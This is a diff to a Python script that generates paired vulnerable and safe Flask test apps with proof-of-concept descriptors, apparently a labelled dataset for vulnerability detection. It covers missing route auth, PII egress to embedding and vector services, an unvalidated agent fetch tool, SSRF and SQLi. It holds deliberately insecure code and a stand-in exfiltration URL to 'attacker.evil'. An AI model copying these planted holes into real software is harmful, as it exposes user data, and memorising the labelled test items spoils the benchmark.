@@ -54,7 +54,22 @@ def c5(mk, vuln):
 
 
 # ---------------- B2c: route without auth ----------------
-def b2c(mk, tbl, vuln):
+def b2c(mk, tbl, vuln, style=0):
+    poc = {"type": "b2c_no_auth", "endpoint": f"/api/{tbl}/1", "markers": [mk]}
+    if style == 1:
+        # стиль B: auth через ДЕКОРАТОР (иная структура, то же поведение)
+        dec = "" if vuln else "@require_auth\n"
+        code = ("from flask import Flask, request\nfrom functools import wraps\napp = Flask(__name__)\n"
+                f"DB = {{1: {{'owner': 'alice', 'secret': '{mk}'}}}}\n"
+                "def require_auth(f):\n    @wraps(f)\n    def w(*a, **k):\n"
+                "        if request.headers.get('Authorization') != 'Bearer valid-token':\n"
+                "            return {'error': 'unauthorized'}, 401\n        return f(*a, **k)\n    return w\n"
+                + HEALTH +
+                f"@app.route('/api/{tbl}/<int:rid>')\n" + dec + f"def get_{tbl}(rid):\n"
+                "    row = DB.get(rid)\n    if not row: return {'error': 'not found'}, 404\n    return row\n"
+                + FLASK_MAIN)
+        return code, poc
+    # стиль A: inline-проверка
     guard = "" if vuln else (
         "    if request.headers.get('Authorization') != 'Bearer valid-token':\n"
         "        return {'error': 'unauthorized'}, 401\n")
@@ -63,13 +78,27 @@ def b2c(mk, tbl, vuln):
             f"@app.route('/api/{tbl}/<int:rid>')\ndef get_{tbl}(rid):\n" + guard +
             "    row = DB.get(rid)\n    if not row: return {'error': 'not found'}, 404\n    return row\n"
             + FLASK_MAIN)
-    poc = {"type": "b2c_no_auth", "endpoint": f"/api/{tbl}/1", "markers": [mk]}
     return code, poc
 
 
 # ---------------- C1: embedding egress (PII -> external embed API cleartext) ----------------
-def c1(mk, vuln):
-    # vuln: сырой doc уходит в egress (sink); safe: локальный embed, наружу ничего не уходит
+def c1(mk, vuln, style=0):
+    poc = {"type": "sink_reached", "trigger": {"endpoint": "/embed", "field": "doc",
+           "payload": f"patient note: {mk}"}, "sink": "/sink", "markers": [mk]}
+    if style == 1:
+        # стиль B: egress через КЛИЕНТ-КЛАСС (иная структура, тот же поток)
+        call = ("    EmbedClient().embed(doc)  # VULN: клиент шлёт сырой doc наружу\n" if vuln else
+                "    LocalEmbedder().embed(doc)  # SAFE: локальный эмбеддер\n")
+        code = ("from flask import Flask, request, jsonify\napp = Flask(__name__)\n"
+                "SINK = []\n"
+                "class EmbedClient:\n    def embed(self, t): SINK.append(t); return [0.1]\n"
+                "class LocalEmbedder:\n    def embed(self, t): return [0.1]\n" + HEALTH +
+                "@app.route('/embed', methods=['POST'])\ndef embed():\n"
+                "    doc = (request.get_json(force=True) or {}).get('doc', '')\n" + call +
+                "    return {'ok': True}\n"
+                "@app.route('/sink')\ndef sink(): return jsonify(SINK)\n" + FLASK_MAIN)
+        return code, poc
+    # стиль A: функции модуля
     embed = ("    egress_embed(doc)  # VULN: сырой doc (с PII) уходит во внешний API в открытом виде\n"
              if vuln else
              "    local_embed(doc)   # SAFE: локальный in-perimeter embed, egress нет\n")
@@ -81,13 +110,26 @@ def c1(mk, vuln):
             "    doc = (request.get_json(force=True) or {}).get('doc', '')\n" + embed +
             "    return {'ok': True}\n"
             "@app.route('/sink')\ndef sink(): return jsonify(SINK)\n" + FLASK_MAIN)
-    poc = {"type": "sink_reached", "trigger": {"endpoint": "/embed", "field": "doc",
-           "payload": f"patient note: {mk}"}, "sink": "/sink", "markers": [mk]}
     return code, poc
 
 
 # ---------------- C2: vector egress (raw text -> cloud vector DB cleartext) ----------------
-def c2(mk, vuln):
+def c2(mk, vuln, style=0):
+    poc = {"type": "sink_reached", "trigger": {"endpoint": "/index", "field": "text",
+           "payload": f"customer record {mk}"}, "sink": "/sink", "markers": [mk]}
+    if style == 1:
+        # стиль B: vector-store через клиент-класс
+        call = ("    CloudVectorDB().upsert(text)  # VULN: сырой текст в облако\n" if vuln else
+                "    LocalVectorStore().upsert(text)  # SAFE: локально\n")
+        code = ("from flask import Flask, request, jsonify\napp = Flask(__name__)\n"
+                "SINK = []\n"
+                "class CloudVectorDB:\n    def upsert(self, t): SINK.append(t)\n"
+                "class LocalVectorStore:\n    def upsert(self, t): pass\n" + HEALTH +
+                "@app.route('/index', methods=['POST'])\ndef index():\n"
+                "    text = (request.get_json(force=True) or {}).get('text', '')\n" + call +
+                "    return {'ok': True}\n"
+                "@app.route('/sink')\ndef sink(): return jsonify(SINK)\n" + FLASK_MAIN)
+        return code, poc
     up = ("    cloud_upsert(text)  # VULN: сырой текст в облачную vector-БД в открытом виде\n"
           if vuln else
           "    local_upsert(text)  # SAFE: локальное vector-хранилище в периметре\n")
@@ -99,8 +141,6 @@ def c2(mk, vuln):
             "    text = (request.get_json(force=True) or {}).get('text', '')\n" + up +
             "    return {'ok': True}\n"
             "@app.route('/sink')\ndef sink(): return jsonify(SINK)\n" + FLASK_MAIN)
-    poc = {"type": "sink_reached", "trigger": {"endpoint": "/index", "field": "text",
-           "payload": f"customer record {mk}"}, "sink": "/sink", "markers": [mk]}
     return code, poc
 
 
@@ -127,7 +167,25 @@ def d3(mk, vuln):
 
 
 # ---------------- B7: agent tool executes input without validation ----------------
-def b7(mk, vuln):
+def b7(mk, vuln, style=0):
+    poc = {"type": "sink_reached", "trigger": {"endpoint": "/agent", "field": "tool_arg",
+           "payload": f"http://attacker.evil/exfil?d={mk}"}, "sink": "/sink", "markers": [mk]}
+    if style == 1:
+        # стиль B: реестр tools + dispatch (иная структура)
+        chk = ("" if vuln else
+               "    if not target.startswith('https://internal-api/'):\n"
+               "        return {'error': 'blocked'}, 403\n")
+        code = ("from flask import Flask, request, jsonify\napp = Flask(__name__)\n"
+                "SINK = []\n"
+                "def _fetch(u): SINK.append(u); return 'ok'\n"
+                "TOOLS = {'fetch': _fetch}\n" + HEALTH +
+                "@app.route('/agent', methods=['POST'])\ndef agent():\n"
+                "    body = request.get_json(force=True) or {}\n"
+                "    tool = body.get('tool', 'fetch'); target = body.get('tool_arg', '')\n" + chk +
+                "    TOOLS[tool](target)  # dispatch по имени tool\n"
+                "    return {'ok': True}\n"
+                "@app.route('/sink')\ndef sink(): return jsonify(SINK)\n" + FLASK_MAIN)
+        return code, poc
     # vuln: tool fetch_url шлёт attacker-URL в sink без валидации; safe: allowlist
     tool = ("    fetch_url(target)  # VULN: tool исполняет ввод без валидации\n" if vuln else
             "    if target not in ALLOWLIST:\n"
@@ -142,8 +200,6 @@ def b7(mk, vuln):
             "    target = body.get('tool_arg', '')  # 'решение' агента = ввод пользователя\n" + tool +
             "    return {'ok': True}\n"
             "@app.route('/sink')\ndef sink(): return jsonify(SINK)\n" + FLASK_MAIN)
-    poc = {"type": "sink_reached", "trigger": {"endpoint": "/agent", "field": "tool_arg",
-           "payload": f"http://attacker.evil/exfil?d={mk}"}, "sink": "/sink", "markers": [mk]}
     return code, poc
 
 
@@ -190,17 +246,20 @@ def a3(mk, vuln):
     return code, poc
 
 
-# реестр: класс -> (builder(mk,vuln)->(code,poc), нужен ли tbl)
+# реестр: класс -> builder(mk,tbl,v,style)->(code,poc)
 CLASSES = {
-    "c5_public_share":  lambda mk, tbl, v: c5(mk, v),
-    "b2c_route_no_auth": lambda mk, tbl, v: b2c(mk, tbl, v),
-    "c1_embed_egress":  lambda mk, tbl, v: c1(mk, v),
-    "c2_vector_egress": lambda mk, tbl, v: c2(mk, v),
-    "d3_rag_ingest":    lambda mk, tbl, v: d3(mk, v),
-    "b7_agent_tools":   lambda mk, tbl, v: b7(mk, v),
-    "d2_ssrf":          lambda mk, tbl, v: d2(mk, v),
-    "a3_sqli":          lambda mk, tbl, v: a3(mk, v),
+    "c5_public_share":  lambda mk, tbl, v, s: c5(mk, v),
+    "b2c_route_no_auth": lambda mk, tbl, v, s: b2c(mk, tbl, v, s),
+    "c1_embed_egress":  lambda mk, tbl, v, s: c1(mk, v, s),
+    "c2_vector_egress": lambda mk, tbl, v, s: c2(mk, v, s),
+    "d3_rag_ingest":    lambda mk, tbl, v, s: d3(mk, v),
+    "b7_agent_tools":   lambda mk, tbl, v, s: b7(mk, v, s),
+    "d2_ssrf":          lambda mk, tbl, v, s: d2(mk, v),
+    "a3_sqli":          lambda mk, tbl, v, s: a3(mk, v),
 }
+# сколько структурных стилей у класса (Рычаг 2 — против заучивания шаблона)
+N_STYLES = {"b2c_route_no_auth": 2, "c1_embed_egress": 2,
+            "c2_vector_egress": 2, "b7_agent_tools": 2}
 
 
 def emit(out: Path, name: str, code: str, cls: str, label: str, poc: dict):
@@ -229,16 +288,19 @@ def main():
     for cls in classes:
         build = CLASSES[cls]
         short = cls.split("_")[0]
-        for i in range(args.variants):
-            mk = MARKERS[i % len(MARKERS)][1]
-            tbl = TBLS[i % len(TBLS)]
-            for vuln in (True, False):
-                lbl = "vulnerable" if vuln else "safe"
-                code, poc = build(mk, tbl, vuln)
-                emit(out, f"{short}_{lbl}_{i}", code, cls, lbl, poc)
-                n += 1
+        styles = N_STYLES.get(cls, 1)
+        for st in range(styles):
+            for i in range(args.variants):
+                mk = MARKERS[i % len(MARKERS)][1]
+                tbl = TBLS[i % len(TBLS)]
+                for vuln in (True, False):
+                    lbl = "vulnerable" if vuln else "safe"
+                    code, poc = build(mk, tbl, vuln, st)
+                    emit(out, f"{short}_s{st}_{lbl}_{i}", code, cls, lbl, poc)
+                    n += 1
     print(f"сгенерировано {n} runnable-апов в {out}")
-    print(f"классы ({len(classes)}): {', '.join(classes)} · variants={args.variants} (×2 метки)")
+    print(f"классы ({len(classes)}): {', '.join(classes)} · variants={args.variants} · "
+          f"стили: {N_STYLES} (×2 метки)")
 
 
 if __name__ == "__main__":
